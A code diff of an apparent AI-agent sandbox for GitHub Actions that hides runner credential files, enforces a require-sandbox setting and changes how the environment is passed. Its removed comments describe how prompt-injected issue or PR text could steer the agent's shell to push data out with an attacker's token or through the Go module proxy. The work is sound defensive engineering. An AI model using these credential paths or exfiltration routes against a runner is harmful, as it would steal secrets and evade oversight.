+*   1. files and directories the environment points at (`CREDENTIAL_POINTER_VARS`),
 *   2. files in the workspaces that carry a credential's well-known name
-*      (`CREDENTIAL_FILE_NAMES`), looked for a few levels down.
+*      (`CREDENTIAL_FILE_NAMES`), looked for a few levels down, and
+*   3. the runner's own registration files (`RUNNER_REGISTRATION_FILES`: the RSA key it signs in
+*      with and the registration it holds), which sit in its install directory, found from what
+*      the sandbox can see of it (see `runnerInstallDirs`) and added to by the host.
 *
 * A file is covered with `/dev/null`, a directory with an empty read-only tmpfs, both in the
 * shell's mount namespace only: the host and the next step still see the real ones. A path
@@ -34440,20 +34632,31 @@ const CREDENTIAL_FILE_NAMES = [
 ];
 /** The one directory never entered: git's own store, which the sandbox makes read-only. */
 const SKIPPED_DIRS = /* @__PURE__ */ new Set([".git"]);
-const diskProbe = { readdir: (path) => readdirSync(path, { withFileTypes: true }) };
+/**
+* The GitHub Actions runner's registration files, by name, in its install directory: the OAuth
+* client it signs in as (`.credentials`), the RSA private key that proves it (`.credentials_rsaparams`)
+* and the agent registration (`.runner`). A step that reads them can act as the runner.
+*/
+const RUNNER_REGISTRATION_FILES = [
+	".runner",
+	".credentials",
+	".credentials_rsaparams"
+];
+const diskReaddir = (path) => readdirSync(path, { withFileTypes: true });
 /**
 * Files under `roots`, at any depth and with no symlink followed, whose name is one of
 * `CREDENTIAL_FILE_NAMES`. Only names are looked at, so a tree with a large `node_modules`
 * costs a directory listing per directory. A directory that exists but cannot be listed
 * throws: a credential file in it could not be hidden, so the shell is not started.
 */
-function findCredentialFiles(roots, probe = diskProbe) {
+function findCredentialFiles(roots, probe = {}) {
+	const readdir = probe.readdir ?? diskReaddir;
 	const found = /* @__PURE__ */ new Set();
 	const pending = [...new Set(roots.filter((r) => r && isAbsolute(r)).map(normalize$2))];
 	for (let dir = pending.pop(); dir !== void 0; dir = pending.pop()) {
 		let entries;
 		try {
-			entries = probe.readdir(dir);
+			entries = readdir(dir);
 		} catch (error) {
 			const code = error.code;
 			if (code === "ENOENT" || code === "ENOTDIR") continue;
@@ -34478,6 +34681,60 @@ function pointerPaths(env, pointers) {
 	}
 	return [...out];
 }
+/** The directories that may hold a runner's registration files, as far as the sandbox can tell. */
+function runnerInstallDirs(env, probe) {
+	const dirs = /* @__PURE__ */ new Set();
+	const add = (dir) => {
+		if (dir && isAbsolute(dir) && normalize$2(dir) !== "/") dirs.add(normalize$2(dir));
+	};
+	for (const name of [
+		"RUNNER_TEMP",
+		"RUNNER_WORKSPACE",
+		"RUNNER_TOOL_CACHE",
+		"GITHUB_WORKSPACE"
+	]) {
+		const value = env[name];
+		if (!value || !isAbsolute(value)) continue;
+		let workRoot;
+		if (basename(value) === "_temp" || basename(value) === "_tool") workRoot = dirname(value);
+		else for (let dir = normalize$2(value); dir !== dirname(dir); dir = dirname(dir)) if (basename(dir) === "_work" || basename(dir) === "work") {
+			workRoot = dir;
+			break;
+		}
+		if (workRoot) {
+			add(workRoot);
+			add(dirname(workRoot));
+		}
+	}
+	const execPath = probe.execPath ?? process.execPath;
+	const externals = execPath.indexOf("/externals/");
+	if (externals > 0) add(execPath.slice(0, externals));
+	const home = env.HOME;
+	if (home && isAbsolute(home) && normalize$2(home) !== "/") {
+		const list = (dir) => {
+			try {
+				return (probe.readdir ?? diskReaddir)(dir);
+			} catch (error) {
+				const code = error.code;
+				if (code === "ENOENT" || code === "ENOTDIR" || code === "EACCES") return [];
+				throw error;
+			}
+		};
+		for (const entry of list(home)) {
+			if (!entry.isDirectory()) continue;
+			if (/^(actions[-_.]?)?runner/i.test(entry.name)) add(join(home, entry.name));
+			if (entry.name === "runners") {
+				for (const version of list(join(home, entry.name))) if (version.isDirectory()) add(join(home, entry.name, version.name));
+			}
+		}
+	}
+	return [...dirs];
+}
+/** The runner's registration files that exist in `runnerInstallDirs`, never one inside a workspace. */
+function runnerRegistrationPaths(env, workspaces, probe) {
+	const spaces = workspaces.filter((ws) => ws && isAbsolute(ws)).map(normalize$2);
+	return runnerInstallDirs(env, probe).flatMap((dir) => RUNNER_REGISTRATION_FILES.map((name) => join(dir, name))).filter((path) => !spaces.some((ws) => within$1(path, ws)));
+}
 /** What `path` is, once symlinks are followed; `undefined` when it does not exist. */
 function inspect(path) {
 	try {
@@ -34497,7 +34754,7 @@ function inspect(path) {
 /** The credential files and directories that existed at the first launch: real path to `dev:ino`. */
 let recorded;
 /** `CredentialCover.credentialHideCommands` over `pointers`. */
-function hideCommands(pointers, env, workspaces, mount, probe) {
+function hideCommands(pointers, hostFiles, env, workspaces, mount, probe) {
 	const roots = [...workspaces, ...env.RUNNER_TEMP ? [env.RUNNER_TEMP] : []];
 	const spaces = workspaces.filter((ws) => ws && isAbsolute(ws)).map(normalize$2);
 	const targets = /* @__PURE__ */ new Map();
@@ -34506,6 +34763,25 @@ function hideCommands(pointers, env, workspaces, mount, probe) {
 		if (!found) continue;
 		if (found.kind === "dir" && spaces.some((ws) => within$1(ws, found.real))) continue;
 		targets.set(found.real, {
+			kind: found.kind,
+			id: found.id
+		});
+	}
+	for (const path of runnerRegistrationPaths(env, workspaces, probe)) {
+		let found;
+		try {
+			found = inspect(path);
+		} catch {
+			continue;
+		}
+		if (found?.kind === "file") targets.set(found.real, {
+			kind: found.kind,
+			id: found.id
+		});
+	}
+	for (const path of hostFiles) {
+		const found = inspect(path);
+		if (found) targets.set(found.real, {
 			kind: found.kind,
 			id: found.id
 		});
@@ -34541,18 +34817,25 @@ function hideCommands(pointers, env, workspaces, mount, probe) {
 * read a credential file's path from, which no generic list can know. They are read and hidden
 * like `CREDENTIAL_POINTER_VARS`, after them, never in place of them. The runner and `shellEnv`
 * build it from the installed host's `credentialEnv.pointers`, so a host does not call it; the
-* list is copied, so a later change to the caller's array changes nothing.
+* list is copied, so a later change to the caller's array changes nothing. `hostFiles` are
+* absolute paths of credential files that sit where no variable points and no name is found by
+* (the host's own runner or agent registration), covered on top of what is found; one that is
+* not absolute throws.
 */
-function credentialCover(hostPointers) {
+function credentialCover(hostPointers, hostFiles = []) {
 	const pointers = [...CREDENTIAL_POINTER_VARS, ...hostPointers];
+	const files = hostFiles.map((path) => {
+		if (!isAbsolute(path) || normalize$2(path) === "/") throw new Error(`the sandbox host's credential file ${JSON.stringify(path)} is not an absolute path; refusing to start the shell`);
+		return normalize$2(path);
+	});
 	const pointerNames = new Set(pointers.map((name) => name.toUpperCase()));
 	return {
 		isCredentialPointerName: (name) => pointerNames.has(name.toUpperCase()),
 		credentialPointerPaths: (env) => pointerPaths(env, pointers),
-		credentialHideCommands: (env, workspaces, mount, probe = diskProbe) => hideCommands(pointers, env, workspaces, mount, probe)
+		credentialHideCommands: (env, workspaces, mount, probe = {}) => hideCommands(pointers, files, env, workspaces, mount, probe)
 	};
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/runner.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/runner.js
 /**
 * The namespace runner: how a sandboxed command is started.
 *
@@ -34581,6 +34864,19 @@ function credentialCover(hostPointers) {
 function isCiRun() {
 	return process.env.CI === "true" || process.env.GITHUB_ACTIONS === "true" || process.env.TF_BUILD?.toLowerCase() === "true" || process.env.GITLAB_CI === "true";
 }
+/**
+* Has the host asked that no command run unsandboxed (`SandboxHost.requireSandbox`)? False until
+* a host is set: nothing is started without one.
+*/
+function sandboxRequired() {
+	try {
+		return getSandboxHost().requireSandbox === true;
+	} catch {
+		return false;
+	}
+}
+/** why a command was refused where the host requires the sandbox and the runner has none. */
+const SANDBOX_REQUIRED_MESSAGE = "the sandbox is required (the host's requireSandbox) but this runner cannot give one (neither unshare nor sudo unshare works for this user, or the user is root), so the command was not run unsandboxed";
 /** variables other CI services set that `isCiRun` does not look at, named in the warning when the sandbox is off. */
 const UNRECOGNISED_CI_MARKERS = [
 	"JENKINS_URL",
@@ -34595,10 +34891,10 @@ let detectedSandboxMethod;
 /** detect which sandbox method is available on this system */
 function detectSandboxMethod() {
 	if (detectedSandboxMethod !== void 0) return detectedSandboxMethod;
-	if (!isCiRun()) {
+	if (!isCiRun() && !sandboxRequired()) {
 		detectedSandboxMethod = "none";
 		const other = UNRECOGNISED_CI_MARKERS.filter((name) => process.env[name]);
-		if (other.length > 0) log$1.warning(`sandbox disabled: this looks like a CI run (${other.join(", ")} is set) but not one the sandbox recognises (CI=true, GITHUB_ACTIONS, TF_BUILD or GITLAB_CI), so commands run unsandboxed; set CI=true to turn the sandbox on`);
+		if (other.length > 0) log$1.warning(`sandbox disabled: this looks like a CI run (${other.join(", ")} is set) but not one the sandbox recognises (CI=true, GITHUB_ACTIONS, TF_BUILD or GITLAB_CI), so commands run unsandboxed; set CI=true to turn the sandbox on, or have the host set requireSandbox to refuse any command it cannot sandbox`);
 		else log$1.debug("sandbox disabled (not a CI run)");
 		return "none";
 	}
@@ -34649,13 +34945,74 @@ function detectSandboxMethod() {
 	return "none";
 }
 /**
-* Variable names that change what a program loads or runs before its own code does: the dynamic
-* loader's and glibc's, and the startup files, options and hooks of `bash`. Not given to a
-* program that runs as root.
+* What the dropped shell runs first under `sudo unshare`: it reads the command's environment from
+* its stdin and exports it. Entries are `NAME=value` each ended by a NUL, which neither a name nor
+* a value can hold, and the list ends with an empty entry, so a stream that was cut short is told
+* from a complete one and the command is not started with part of its environment. `read` leaves
+* the offset of a file just past what it took, so what follows the terminator is the command's own
+* stdin; with none (`keepStdin` false) stdin is closed over to `/dev/null` once the environment
+* is read, as it was before the environment came this way. The loop variables are unset again
+* before the command runs.
 */
-const ROOT_UNSAFE_ENV = /^(LD_|BASH_FUNC_|GLIBC_|MALLOC_)|^(GCONV_PATH|LOCPATH|NLSPATH|HOSTALIASES|RES_OPTIONS|BASH_ENV|ENV|SHELLOPTS|BASHOPTS|PS4|PROMPT_COMMAND|IFS|CDPATH|GLOBIGNORE)$/;
-function isRootUnsafeEnvName(name) {
-	return ROOT_UNSAFE_ENV.test(name);
+function envReader(keepStdin) {
+	return "__sbx_env_done=; while IFS= read -r -d '' __sbx_env_entry; do [ -n \"$__sbx_env_entry\" ] || { __sbx_env_done=1; break; }; export -- \"$__sbx_env_entry\" 2>/dev/null; done; [ -n \"$__sbx_env_done\" ] || { echo \"the sandbox could not read the environment of the command, so it was not started\" >&2; exit 125; }; unset __sbx_env_entry __sbx_env_done; " + (keepStdin ? "" : "exec 0</dev/null; ");
+}
+/**
+* A file holding `data`, opened for reading from its start and already unlinked, so the data is
+* reachable only through the descriptor: no path is left for another process to open, and nothing
+* remains if the host dies. The caller closes it. It is handed to the launcher as its stdin in
+* place of the pipe node would make, which is a socket pair, and `bash` takes a socket on stdin
+* for a remote shell daemon's and then reads `~/.bashrc`, as whoever it runs as.
+*/
+function openUnlinkedFile(data) {
+	const dir = mkdtempSync(join(tmpdir(), "sbx-stdin-"));
+	try {
+		const path = join(dir, "stdin");
+		writeFileSync(path, data, {
+			flag: "wx",
+			mode: 384
+		});
+		return openSync(path, "r");
+	} finally {
+		rmSync(dir, {
+			recursive: true,
+			force: true
+		});
+	}
+}
+/** `use` with a descriptor over `data` (see {@link openUnlinkedFile}), closed after. */
+function withStdinFile(data, use) {
+	const fd = openUnlinkedFile(data);
+	try {
+		return use(fd);
+	} finally {
+		closeSync(fd);
+	}
+}
+/** names already warned about, so a variable the shell cannot carry is named once. */
+const uncarriedNames = /* @__PURE__ */ new Set();
+/**
+* The command's environment as the stream `envReader` reads. A name that is not a shell
+* identifier (`INPUT_MAX-ITERATIONS`) cannot be exported by a shell, and a value with a NUL
+* cannot be an environment value at all: both are left out, and the name (never the value) is
+* logged once.
+*/
+function environmentStream(env) {
+	const entries = [];
+	const left = [];
+	for (const [name, value] of Object.entries(env)) {
+		if (value === void 0) continue;
+		if (!/^[A-Za-z_][A-Za-z0-9_]*$/.test(name) || value.includes("\0")) {
+			if (!uncarriedNames.has(name)) {
+				uncarriedNames.add(name);
+				left.push(name);
+			}
+			continue;
+		}
+		entries.push(`${name}=${value}\0`);
+	}
+	if (left.length > 0) log$1.warning(`sandbox: not passed to the sandboxed command, because a shell cannot export a variable of that name or value: ${left.join(", ")}`);
+	return Buffer.from(`${entries.join("")}\0`, "utf8");
 }
 /** the programs each sandbox method is made of. */
 const UNSHARE_PROGRAMS = [
@@ -34818,7 +35175,7 @@ function buildFsMounts(repoDir, bins) {
 		sealCommands(sealed, bins.mount),
 		tempDir ? hideCommands$1(host.hiddenPaths?.(tempDir) ?? [], bins.mount) : "",
 		homeSealCommands(process.env.HOME, workspaces, bins.mount, host.homeCredentialPaths),
-		credentialCover(hostCredentialEnv().pointers).credentialHideCommands(process.env, workspaces, bins.mount)
+		credentialCover(hostCredentialEnv().pointers, host.runnerCredentialFiles).credentialHideCommands(process.env, workspaces, bins.mount)
 	].filter(Boolean).join(" ");
 }
 /**
@@ -35044,18 +35401,9 @@ function sandboxInvocation(method, params) {
 			}
 		};
 	}
-	const envArgs = [];
-	const afterDrop = [];
-	for (const [k, v] of Object.entries(envWithoutPath)) {
-		if (v === void 0) continue;
-		if (!isRootUnsafeEnvName(k)) envArgs.push(`${k}=${v}`);
-		else if (/^[A-Za-z_][A-Za-z0-9_]*$/.test(k)) afterDrop.push(`export ${k}=${shSingleQuote(v)};`);
-	}
-	const exportAfterDrop = afterDrop.length > 0 ? `${afterDrop.join(" ")} ` : "";
 	const { uid, gid } = userInfo();
 	const dropArgs = dropPrivilegesArgs(uid, gid);
 	const userCommand = params.timeoutMs && params.timeoutMs > 0 ? `${shSingleQuote(root.timeout)} --kill-after=5 --signal=TERM ${Math.ceil(params.timeoutMs / 1e3)}s ${shSingleQuote(root.bash)} -c ${shSingleQuote(params.command)}` : params.command;
-	envArgs.push(`SANDBOX_PATH=${sandboxPath}`);
 	const netup = net ? `${netnsStartupScript({
 		socketPath: relaySocket,
 		nodePath: process.execPath,
@@ -35067,7 +35415,7 @@ function sandboxInvocation(method, params) {
 		args: [
 			root.env,
 			`PATH=${TRUSTED_PATH}`,
-			...envArgs,
+			`SANDBOX_PATH=${sandboxPath}`,
 			root.unshare,
 			"--pid",
 			"--fork",
@@ -35075,9 +35423,10 @@ function sandboxInvocation(method, params) {
 			...netFlag,
 			root.bash,
 			"-c",
-			`${setup} ${netup}exec ${shSingleQuote(root.setpriv)} ${dropArgs.join(" ")} ${shSingleQuote(root.bash)} -c ${shSingleQuote(exportAfterDrop + pathRestore + homeInit + userCommand)}`
+			`${setup} ${netup}exec ${shSingleQuote(root.setpriv)} ${dropArgs.join(" ")} ${shSingleQuote(root.bash)} -c ${shSingleQuote(envReader(params.keepStdin === true) + pathRestore + homeInit + userCommand)}`
 		],
-		env: {}
+		env: {},
+		stdin: environmentStream(envWithoutPath)
 	};
 }
 /** is the shell sandboxed (CI) with its network restricted to the allow-list? */
@@ -35102,11 +35451,19 @@ function canIsolateNetwork(method) {
 		socketPath: stand
 	});
 	try {
-		netnsAvailable = spawnSync(probe.cmd, probe.args, {
+		netnsAvailable = (probe.stdin ? withStdinFile(probe.stdin, (fd) => spawnSync(probe.cmd, probe.args, {
+			timeout: 15e3,
+			stdio: [
+				fd,
+				"ignore",
+				"ignore"
+			],
+			env: probe.env
+		})) : spawnSync(probe.cmd, probe.args, {
 			timeout: 15e3,
 			stdio: "ignore",
 			env: probe.env
-		}).status === 0;
+		})).status === 0;
 	} catch {
 		netnsAvailable = false;
 	}
@@ -35148,7 +35505,9 @@ function spawnShell(params) {
 		detached: true
 	};
 	const sandboxMethod = detectSandboxMethod();
-	if (isCiRun() && sandboxMethod === "none") throw new Error("pid namespace isolation is required in CI but unavailable (both unshare and sudo unshare failed)");
+	const ci = isCiRun();
+	if (sandboxMethod === "none" && sandboxRequired()) throw new Error(SANDBOX_REQUIRED_MESSAGE);
+	if (ci && sandboxMethod === "none") throw new Error("pid namespace isolation is required in CI but unavailable (both unshare and sudo unshare failed)");
 	if (sandboxMethod === "none") return spawn("bash", ["-c", params.command], spawnOpts);
 	const repoRoot = resolveRepoRoot();
 	let socketPath;
@@ -35164,12 +35523,16 @@ function spawnShell(params) {
 		timeoutMs: params.timeoutMs,
 		socketPath,
 		offline: params.offline,
-		privateHome: params.privateHome
+		privateHome: params.privateHome,
+		keepStdin: params.input !== void 0
 	});
-	const child = spawn(invocation.cmd, invocation.args, {
+	const launch = (stdio) => spawn(invocation.cmd, invocation.args, {
 		...spawnOpts,
+		stdio,
 		env: invocation.env
 	});
+	const { stdin } = invocation;
+	const child = stdin ? withStdinFile(params.input ? Buffer.concat([stdin, params.input]) : stdin, (fd) => launch([fd, ...Array.isArray(params.stdio) ? params.stdio.slice(1) : [params.stdio, params.stdio]])) : launch(params.stdio);
 	trackSandboxChild(child, sandboxMethod);
 	return child;
 }
@@ -35290,6 +35653,7 @@ async function runSandboxed(params) {
 			"pipe",
 			"pipe"
 		],
+		...params.input === void 0 ? {} : { input: params.input },
 		timeoutMs: params.timeout,
 		offline,
 		...params.egressHosts === void 0 ? {} : { egressHosts: params.egressHosts },
@@ -35368,7 +35732,7 @@ async function runSandboxed(params) {
 */
 function sandboxMode() {
 	if (detectSandboxMethod() !== "none") return "sandboxed";
-	return isCiRun() ? "unavailable" : "unsandboxed";
+	return isCiRun() || sandboxRequired() ? "unavailable" : "unsandboxed";
 }
 /**
 * `runSandboxed`, blocking, for the callers that are synchronous and need no network: the
@@ -35388,18 +35752,19 @@ function runSandboxedOfflineSync(params) {
 		timeoutMs: params.timeout,
 		offline: true
 	});
-	const result = spawnSync(invocation.cmd, invocation.args, {
+	const run = (stdin) => spawnSync(invocation.cmd, invocation.args, {
 		cwd: params.cwd,
 		env: invocation.env,
 		encoding: "utf-8",
 		stdio: [
-			"ignore",
+			stdin,
 			"pipe",
 			"pipe"
 		],
 		timeout: params.timeout + 1e4,
 		maxBuffer: params.maxBuffer
 	});
+	const result = invocation.stdin ? withStdinFile(invocation.stdin, run) : run("ignore");
 	return {
 		status: result.status,
 		stdout: result.stdout ?? "",
@@ -35407,7 +35772,7 @@ function runSandboxedOfflineSync(params) {
 		...result.error ? { error: result.error.message } : {}
 	};
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/shellEnv.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/shellEnv.js
 /**
 * The environment of the sandboxed shell and of the lifecycle hooks that run in it.
 *
@@ -35471,7 +35836,7 @@ function shellEnv(mode) {
 	const hostNames = new Set(host.names.map((name) => name.toUpperCase()));
 	return Object.fromEntries(Object.entries(resolveEnv(mode)).filter(([name]) => !isPublishCredentialName(name) && !isCredentialPointerName(name) && !hostNames.has(name.toUpperCase())));
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/pathMatch.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/pathMatch.js
 /**
 * The path handling that sits around the glob compiler, written once.
 *
@@ -36551,89 +36916,6 @@ function parseModuleInterfaceSites(hcl) {
 		outputs
 	};
 }
-// src/mcp/shellNetworkPolicy.ts
-/**
-* the registries the shell reaches by default: the Python wheel host and the Terraform / OpenTofu
-* registries. `registry.npmjs.org` is not one, nor is its alias `registry.yarnpkg.com` (`yarn publish`
-* uses it): a repo that installs from npm or yarn adds the one it needs. `pypi.org` is not one either
-* (see `WITHHELD_SHELL_NETWORK_HOSTS`).
-*/
-const NON_GITHUB_SHELL_NETWORK_HOSTS = [
-	"files.pythonhosted.org",
-	"registry.terraform.io",
-	"releases.hashicorp.com",
-	"registry.opentofu.org"
-];
-/**
-* the GitHub hosts of the defaults: the shell gets all of them, the engine's Terraform only what
-* its tree names. They are the read-only download hosts. `github.com` is not one (`git push`
-* and the web write endpoints take any token the attacker supplies), nor is `api.github.com`
-* (comments, issues, gists): see `WITHHELD_SHELL_NETWORK_HOSTS` and `shell_network_allow`.
-*/
-const GITHUB_SHELL_NETWORK_HOSTS = [
-	"codeload.github.com",
-	"objects.githubusercontent.com",
-	"release-assets.githubusercontent.com"
-];
-/**
-* Hosts that are NOT in the defaults because text injected into the agent could steer the shell to
-* write to them with a token the attacker supplies: `github.com` (`git push` of the checkout) and
-* `pypi.org` (a package publish). A workflow puts one back with the `shell_network_restore` action
-* input; `.arkwarden.yml` cannot, so an entry naming one in `shell_network_allow` is ignored.
-*/
-const WITHHELD_SHELL_NETWORK_HOSTS = ["github.com", "pypi.org"];
-/**
-* Hosts the shell may reach with no configuration: what the package managers and
-* Terraform / OpenTofu need to install and `init`. Exact hostnames, or `*.host`
-* for every subdomain of host.
-*
-*  - npm and yarn: neither registry is a default. `registry.npmjs.org` takes
-*    publishes with any token, and `registry.yarnpkg.com` is the same registry under
-*    another name; a repo that installs with npm, yarn or pnpm, or has corepack
-*    fetch pnpm, adds the host with `shell_network_allow`.
-*  - pip: the file host its wheels come from. The index, `pypi.org`, is withheld
-*    (`WITHHELD_SHELL_NETWORK_HOSTS`), so a `pip install` needs the workflow's `shell_network_restore`.
-*  - Terraform / OpenTofu: service discovery and the provider listing
-*    (`registry.*`) and the HashiCorp provider binaries (`releases.hashicorp.com`).
-*  - GitHub (`GITHUB_SHELL_NETWORK_HOSTS`): the archive and release-asset download hosts, for
-*    what the shell's own tools fetch. `github.com` (a `git push` goes there) and `api.github.com`
-*    are NOT defaults: `github.com` comes back only with the workflow's `shell_network_restore`,
-*    the REST API with `shell_network_allow`. `terraform init` still reaches `github.com` where
-*    the tree's own module sources and providers name it (`terraform/egressHosts.ts`).
-*
-* Every one of these is read-only to an unauthenticated client, and the shell's
-* environment carries no GitHub or registry token (`shellEnv`). That limits what
-* the allow-list can be used for; it does NOT make the hosts incapable of taking
-* data. An allow-list limits destinations, not what is done at them: an
-* authenticated upload to an allowed service (a `git push`, a PyPI publish, or
-* an opted-in GitHub API write or `npm` publish) would still go through with a token the agent
-* obtained, so the shell is never given one.
-*
-* THE ENGINE'S TERRAFORM DOES NOT GET THE GITHUB HOSTS BY DEFAULT. `init` and
-* `plan` run `*.tf` the agent wrote, with the cloud credentials of a plan in the
-* environment, and a token the attacker supplies (carried in injected issue or
-* PR text) needs no token from the shell to write to `api.github.com`. So `init` gets
-* only the GitHub hosts the tree's own `module` sources and providers name (see
-* `terraform/egressHosts.ts`), and never `api.github.com`, and `plan` gets no GitHub
-* host at all; a host the repo itself lists in `shell_network_allow` stays allowed for
-* the shell and for `init`.
-*
-* A host that accepts anonymous writes (a paste site, a public bucket) is never
-* a default. Neither is the Go module proxy (`proxy.golang.org`,
-* `sum.golang.org`): it fetches ANY module path from ANY origin on a client's
-* behalf, so a module path can carry data out to a server the repo does not
-* control. A repo that runs Go or Terratest adds those two hosts itself, with
-* `shell_network_allow`.
-*/
-const DEFAULT_SHELL_NETWORK_HOSTS = [...NON_GITHUB_SHELL_NETWORK_HOSTS, ...GITHUB_SHELL_NETWORK_HOSTS];
-/** the allow-list as it is until a run configures it: the defaults only. */
-function defaultShellNetworkPolicy() {
-	return {
-		mode: "allowlist",
-		hosts: [...DEFAULT_SHELL_NETWORK_HOSTS],
-		extra: []
-	};
-}
 // src/mcp/treeSnapshot.ts
 const fsIo = {
 	walk: walkFilesBySuffixDetailed,
@@ -37091,58 +37373,6 @@ function egressEnvFor(tool, directive, extraHosts = []) {
 		NO_PROXY: allowed,
 		no_proxy: allowed
 	};
-}
-// node_modules/.pnpm/@arkwarden+core@0.3.4/node_modules/@arkwarden/core/dist/env.js
-/**
-* A directory path held in `envVar`, or undefined when unset. Unlike
-* {@link readEnv} this does NOT trim: a path may legitimately end in a space on
-* POSIX, and the value is produced by the host, not by a user typing into YAML.
-*/
-function readEnvDir(envVar) {
-	return process.env[envVar] || void 0;
-}
-/**
-* A directory path held in `envVar`, throwing when it isn't set — the single
-* home for the guard that call sites otherwise re-implement with drifting
-* messages.
-*
-* `context` names the caller (typically a tool name) and `hint` is the
-* host-specific tail of the message, e.g.
-* `requireEnvDir("ARKWARDEN_TEMP_DIR", { context: "checkout_pr", hint: "must run in arkwarden action context" })`
-* ⇒ `"ARKWARDEN_TEMP_DIR not set - checkout_pr must run in arkwarden action context"`.
-*/
-function requireEnvDir(envVar, options) {
-	const dir = readEnvDir(envVar);
-	if (!dir) {
-		const context = options?.context;
-		const hint = options?.hint;
-		throw new Error(context && hint ? `${envVar} not set - ${context} ${hint}` : `${envVar} not set`);
-	}
-	return dir;
-}
-// src/utils/env.ts
-/**
-* Typed accessors for process env.
-*
-* Provider API-key names live in `@arkwarden/models/catalog`; the Cloud
-* host/allowlist in `cloudFetchCore.ts`.
-*/
-/** The action's shared temp dir env var, created by `createTempDirectory()` in setup.ts. */
-const TEMP_DIR_ENV = `${ENV_PREFIX}TEMP_DIR`;
-/** The action's shared temp dir, or undefined outside an ArkWarden action run. */
-function readTempDir() {
-	return readEnvDir(TEMP_DIR_ENV);
-}
-/**
-* The action's shared temp dir, throwing when it isn't set. Pass `context` (a
-* tool name) to keep the "must run in arkwarden action context" hint the
-* checkout/commit tools surface.
-*/
-function getTempDir(context) {
-	return requireEnvDir(TEMP_DIR_ENV, {
-		context,
-		hint: `must run in ${PRODUCT_SLUG} action context`
-	});
 }
 // src/mcp/workspaceTool.ts
 /**
@@ -39851,7 +40081,7 @@ function resolveGateSettings(cwd, explicit, env) {
 		config
 	};
 }
-// node_modules/.pnpm/@arkwarden+sandbox@0.3.5/node_modules/@arkwarden/sandbox/dist/glob.js
+// node_modules/.pnpm/@arkwarden+sandbox@0.3.6/node_modules/@arkwarden/sandbox/dist/glob.js
 /**
 * Glob → anchored RegExp, for path allow/deny lists.
 *
@@ -87027,49 +87257,25 @@ async function runAction(deps) {
 	wf.info(`failing the step: the gate is ${verdict} and fail-on is ${inputs.failOn}`);
 	return 1;
 }
-// src/mcp/sandboxHost.ts
-/**
-* This scanner's part of the sandbox, with `extra` added (see the header). Builds a host and
-* binds nothing: pass it to `setSandboxHost` once, or call {@link installScanSandbox}.
-*/
-function createScanSandboxHost(extra = {}) {
-	const { sealedPaths, hiddenPaths } = extra;
-	return {
-		label: PRODUCT_SLUG,
-		tempDir: readTempDir,
-		requireTempDir: () => getTempDir(),
-		dataDirs: [`/var/lib/${PRODUCT_SLUG}`, ...extra.dataDirs ?? []],
-		...sealedPaths ? { sealedPaths: (tempDir) => sealedPaths(tempDir) } : {},
-		...hiddenPaths ? { hiddenPaths: (tempDir) => hiddenPaths(tempDir) } : {},
-		credentialEnv: {
-			names: ["ARKWARDEN_GITLAB_TOKEN", ...extra.credentialEnv?.names ?? []],
-			pointers: [...extra.credentialEnv?.pointers ?? []]
-		},
-		networkOptOutHint: "Set `shell_network: open` in the repo config to run it with unrestricted network access instead.",
-		egressRefusedMessage: (host, reason) => `» shell network: refused ${displayHost(host)} (${reason}). ${WITHHELD_SHELL_NETWORK_HOSTS.includes(host) ? "If the run needs it, the workflow sets the shell_network_restore input (it cannot come from a file in the checkout)" : `If the run needs it, add the host under shell_network_allow in ${CONFIG_FILE} on the base branch`}`,
-		scopedEgressStartedMessage: (hostCount) => `» shell network: a command that runs the tree's own code gets ${hostCount} allow-listed hosts (GitHub only where its modules and providers name it)`,
-		openNetworkMessage: `» shell network: ${CONFIG_FILE} sets shell_network: open, so the sandboxed shell has unrestricted network access and anything it can read can be sent out of the run`
-	};
-}
-/**
-* Bind this scanner's sandbox host and its shell network defaults to the process, once, before
-* any sandboxed command. The command line and the Action call it at start-up. A second call
-* with a different `extra` throws (the sandbox keeps one host per process).
-*/
-function installScanSandbox(extra = {}) {
-	setSandboxHost(createScanSandboxHost(extra));
-	configureShellNetwork(defaultShellNetworkPolicy());
-}
 // src/action/main.ts
 /** The Action's entry point, bundled into `action/dist/index.mjs`. */
 installScanLogger();
-installScanSandbox();
+const stdout = (text) => {
+	process.stdout.write(text);
+};
+try {
+	installScanSandbox({ requireSandbox: readRequireSandbox(liveEnv()) });
+} catch (error) {
+	new Workflow(liveEnv(), stdout).annotate({
+		level: "error",
+		message: errorMessage(error)
+	});
+	process.exit(1);
+}
 const actionRoot = resolve(dirname(fileURLToPath(import.meta.url)), "..", "..");
 process.exitCode = await runAction({
 	env: liveEnv(),
-	stdout: (text) => {
-		process.stdout.write(text);
-	},
+	stdout,
 	actionRoot
 });
 export {};
